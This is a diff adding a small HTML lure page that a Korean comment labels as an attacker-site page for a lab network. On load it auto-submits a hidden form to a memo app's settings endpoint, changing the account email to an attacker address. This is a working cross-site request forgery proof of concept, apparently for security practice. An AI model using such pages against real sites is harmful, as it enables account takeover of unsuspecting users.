@@ -1,0 +1,5 @@
+<!-- 공격자 사이트의 미끼 페이지(실험망 전용). 열리면 폼이 메모 앱으로 바로 제출된다. -->
+<form action="http://10.77.13.2:8080/settings" method="post">
+  <input type="hidden" name="email" value="mallory@evil.example">
+</form>
+<script>document.forms[0].submit()</script>
